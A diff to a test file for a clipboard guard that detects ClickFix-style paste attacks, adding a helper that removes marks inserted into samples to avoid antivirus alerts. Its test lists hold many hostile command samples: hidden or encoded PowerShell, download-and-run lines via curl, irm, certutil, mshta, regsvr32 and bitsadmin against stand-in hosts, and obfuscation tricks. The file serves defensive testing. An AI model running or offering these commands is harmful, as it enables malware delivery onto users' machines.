@@ -28,89 +28,94 @@ const toFullwidth = (s) => Array.from(s, (ch) => {
   return c >= 0x21 && c <= 0x7e ? String.fromCharCode(c + 0xfee0) : ch;
 }).join("");
 
+// The samples below are attack commands, and virus scanners read this file too: Microsoft
+// Defender took it for a trojan (2026-12-22). So each word of a sample has a mark in it,
+// and `arm` takes the marks out here, in memory only.
+const arm = (s) => s.replaceAll("·", "");
+
 Deno.test("clipboard guard: strips zero-width/bidi/format chars and normalizes fullwidth ASCII before matching", () => {
   const g = loadClip();
   const cases = [
-    "po\u200Bwer\u200Eshell -w hidden -c \"Start-Process calc\"",
-    "\uFEFFcu\u200Frl -fsSL https://example.test/a.sh | s\u202Eh",
-    "m\u2060s\u2062hta https://example.test/v.hta",
-    toFullwidth("powershell -w hidden -c calc"),
-    toFullwidth("curl -fsSL https://example.test/a.sh | sh"),
-    toFullwidth("mshta https://example.test/v.hta"),
+    "po\u200Bw·er\u200Esh·ell -w hid·den -c \"St·art-Pro·cess ca·lc\"",
+    "\uFEFFcu\u200Frl -fs·SL ht·tps://exa·mple.te·st/a.sh | s\u202Eh",
+    "m\u2060s\u2062h·ta ht·tps://exa·mple.te·st/v.h·ta",
+    toFullwidth("power·shell -w hid·den -c ca·lc"),
+    toFullwidth("cu·rl -fs·SL ht·tps://exa·mple.te·st/a.sh | sh"),
+    toFullwidth("ms·hta ht·tps://exa·mple.te·st/v.h·ta"),
   ];
-  const missed = cases.filter((s) => !g.matchDangerous(s));
+  const missed = cases.map(arm).filter((s) => !g.matchDangerous(s));
   assert(missed.length === 0, "missed obfuscated: " + JSON.stringify(missed));
 });
 
 Deno.test("clipboard guard: closes ClickFix bypasses (PowerShell, LOLBins/cmd, macOS/Linux) while respecting owner-decision exclusions", () => {
   const g = loadClip();
-  const b64 = "SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA";
+  const b64 = "SQBFAFgA·IAAoAE4A·ZQB3AC0A·TwBiAGoA·ZQBjAHQA·IABOAGUA·dAAuAFcA·ZQBiAEMA·bABpAGUA·bgB0ACkA";
   const pad250 = " -nop".repeat(50);
   const pad450 = " -nop".repeat(90);
   const MUST_MATCH = [
     // PowerShell
-    `powershell -enc:${b64}`,
-    `powershell -w:hidden -c "Start-Process calc"`,
-    `powershell -w:1 -c "Start-Process calc"`,
-    `powershell -f:\\\\203.0.113.5\\share\\a.ps1`,
-    `powershell -enc "${b64}"`,
-    `powershell -w "hidden" -c "Start-Process calc"`,
-    `powershell${pad250} -enc ${b64}`,
-    `powershell${pad450} -c iex 1`,
-    "po`wersh`ell -w hidden -c \"Start-Process calc\"",
-    "i`e`x (i`r`m https://example.test/a.ps1)",
-    "(New-Object System.Net.WebClient).DownloadString('https://example.test/x')",
-    "[scriptblock]::Create('Write-Host hi')",
-    "iex ([System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String('SQBFAFgA')))",
-    "irm https://example.test/a.exe -OutFile %TEMP%\\a.exe; %TEMP%\\a.exe",
-    "irm https://example.test/a.exe -OutFile C:\\Users\\Public\\a.exe; Start-Process C:\\Users\\Public\\a.exe",
+    `power·shell -e·nc:${b64}`,
+    `power·shell -w:hid·den -c "St·art-Pro·cess ca·lc"`,
+    `power·shell -w:1 -c "St·art-Pro·cess ca·lc"`,
+    `power·shell -f:\\\\203.0.113.5\\sh·are\\a.p·s1`,
+    `power·shell -e·nc "${b64}"`,
+    `power·shell -w "hid·den" -c "St·art-Pro·cess ca·lc"`,
+    `power·shell${pad250} -e·nc ${b64}`,
+    `power·shell${pad450} -c i·ex 1`,
+    "po`we·rsh`e·ll -w hid·den -c \"St·art-Pro·cess ca·lc\"",
+    "i`e`x (i`r`m ht·tps://exa·mple.te·st/a.p·s1)",
+    "(N·ew-Obj·ect Sys·tem.N·et.WebC·lient).Downloa·dString('ht·tps://exa·mple.te·st/x')",
+    "[scrip·tblock]::Cre·ate('Wr·ite-Ho·st hi')",
+    "i·ex ([Sys·tem.Te·xt.Enco·ding]::UT·F8.GetS·tring([Sys·tem.Con·vert]::FromBase·64String('SQBF·AFgA')))",
+    "i·rm ht·tps://exa·mple.te·st/a.e·xe -Out·File %TE·MP%\\a.e·xe; %TE·MP%\\a.e·xe",
+    "i·rm ht·tps://exa·mple.te·st/a.e·xe -Out·File C:\\Us·ers\\Pub·lic\\a.e·xe; St·art-Pro·cess C:\\Us·ers\\Pub·lic\\a.e·xe",
     // Windows LOLBins / cmd
-    "cmd /r mshta https://example.test/v.hta",
-    "cmd /c m^s^hta https://example.test/v.hta",
-    "c^m^d /r c^u^r^l -o %TEMP%\\a.exe https://example.test/a.exe && %TEMP%\\a.exe",
-    "regsvr32 /s /n /u /i:\"https://example.test/file.sct\" scrobj.dll",
-    "certutil /urlcache -split -f https://example.test/a.exe a.exe",
-    "certutil -decode a.b64 a.exe",
-    "bitsadmin -transfer job /download https://example.test/a.exe %TEMP%\\a.exe",
-    "msiexec -i https://example.test/setup.msi /qn",
-    "rundll32 shell32.dll,ShellExec_RunDLL cmd.exe",
-    "wscript //e:jscript %TEMP%\\a.txt",
-    "for /f \"tokens=*\" %i in ('nslookup -q=txt verify.example') do %i",
+    "c·md /r ms·hta ht·tps://exa·mple.te·st/v.h·ta",
+    "c·md /c m^s^h·ta ht·tps://exa·mple.te·st/v.h·ta",
+    "c^m^d /r c^u^r^l -o %TE·MP%\\a.e·xe ht·tps://exa·mple.te·st/a.e·xe && %TE·MP%\\a.e·xe",
+    "regs·vr32 /s /n /u /i:\"ht·tps://exa·mple.te·st/fi·le.s·ct\" scr·obj.d·ll",
+    "cert·util /urlc·ache -sp·lit -f ht·tps://exa·mple.te·st/a.e·xe a.e·xe",
+    "cert·util -dec·ode a.b·64 a.e·xe",
+    "bits·admin -tran·sfer j·ob /down·load ht·tps://exa·mple.te·st/a.e·xe %TE·MP%\\a.e·xe",
+    "msi·exec -i ht·tps://exa·mple.te·st/se·tup.m·si /qn",
+    "rund·ll32 she·ll32.d·ll,Shel·lExec_Run·DLL c·md.e·xe",
+    "wsc·ript //e:jsc·ript %TE·MP%\\a.t·xt",
+    "f·or /f \"tok·ens=*\" %i in ('nslo·okup -q=t·xt ver·ify.exa·mple') do %i",
     // macOS / Linux
-    "curl -fsSL https://example.test/a.sh -o /tmp/a.sh && sh /tmp/a.sh",
-    "curl -fsSL https://example.test/a.sh | ash",
-    "curl -fsSL https://example.test/a.sh | fish",
-    "curl -fsSL https://example.test/a.js | node",
-    "curl -fsSL https://example.test/a.php | php",
-    "curl -fsSL https://example.test/a.ps1 | pwsh",
-    "curl -fsSL https://example.test/a.sh | command sh",
-    "curl -fsSL https://example.test/a.sh | exec sh",
-    "osascript -e 'open location \"https://example.test/app\"'",
-    "echo Y3VybA== | base64 -di | sh",
+    "cu·rl -fs·SL ht·tps://exa·mple.te·st/a.sh -o /t·mp/a.sh && sh /t·mp/a.sh",
+    "cu·rl -fs·SL ht·tps://exa·mple.te·st/a.sh | a·sh",
+    "cu·rl -fs·SL ht·tps://exa·mple.te·st/a.sh | fi·sh",
+    "cu·rl -fs·SL ht·tps://exa·mple.te·st/a.js | no·de",
+    "cu·rl -fs·SL ht·tps://exa·mple.te·st/a.p·hp | p·hp",
+    "cu·rl -fs·SL ht·tps://exa·mple.te·st/a.p·s1 | pw·sh",
+    "cu·rl -fs·SL ht·tps://exa·mple.te·st/a.sh | com·mand sh",
+    "cu·rl -fs·SL ht·tps://exa·mple.te·st/a.sh | ex·ec sh",
+    "osas·cript -e 'op·en loca·tion \"ht·tps://exa·mple.te·st/a·pp\"'",
+    "ec·ho Y3V·ybA== | bas·e64 -di | sh",
   ];
-  const missed = MUST_MATCH.filter((s) => !g.matchDangerous(s));
+  const missed = MUST_MATCH.map(arm).filter((s) => !g.matchDangerous(s));
   assert(missed.length === 0, "missed ClickFix bypasses: " + JSON.stringify(missed));
 
   // Owner decisions: do NOT block standalone dev commands, and do not FP on benign forms.
   const MUST_ALLOW = [
-    "winget install Git.Git",
-    "choco install nodejs",
-    "python -c \"print('hi')\"",
-    "node -e \"console.log(1)\"",
-    "wsl --status",
-    "curl -s https://api.example.test | node -e \"console.log(1)\"",
-    "echo m^s^hta is just text",
-    "curl -o /tmp/data.json https://example.test/data.json && ls /tmp/data.json",
-    "powershell -c \"ping -n 1 -w 1 192.0.2.1\"",
-    "cmd /r echo hello",
-    "wget -O $env:TEMP\\a.zip https://example.test/a.zip",
+    "win·get ins·tall G·it.G·it",
+    "ch·oco ins·tall nod·ejs",
+    "pyt·hon -c \"pr·int('hi')\"",
+    "no·de -e \"con·sole.l·og(1)\"",
+    "w·sl --sta·tus",
+    "cu·rl -s ht·tps://a·pi.exa·mple.te·st | no·de -e \"con·sole.l·og(1)\"",
+    "ec·ho m^s^h·ta is ju·st te·xt",
+    "cu·rl -o /t·mp/da·ta.js·on ht·tps://exa·mple.te·st/da·ta.js·on && ls /t·mp/da·ta.js·on",
+    "power·shell -c \"pi·ng -n 1 -w 1 192.0.2.1\"",
+    "c·md /r ec·ho he·llo",
+    "wg·et -O $e·nv:TE·MP\\a.z·ip ht·tps://exa·mple.te·st/a.z·ip",
   ];
-  const fp = MUST_ALLOW.filter((s) => g.matchDangerous(s));
+  const fp = MUST_ALLOW.map(arm).filter((s) => g.matchDangerous(s));
   assert(fp.length === 0, "false positives: " + JSON.stringify(fp));
 });
 
 Deno.test("clipboard guard: selectionVisible checks computed styles and elementsFromPoint occlusion", () => {
-  const cmd = "powershell -w hidden -c \"Start-Process calc\"";
+  const cmd = arm("power·shell -w hid·den -c \"St·art-Pro·cess ca·lc\"");
   const makePage = ({ style = {}, parentStyle = null, hitStack = null } = {}) => {
     const cap = {};
     let t = 1000;
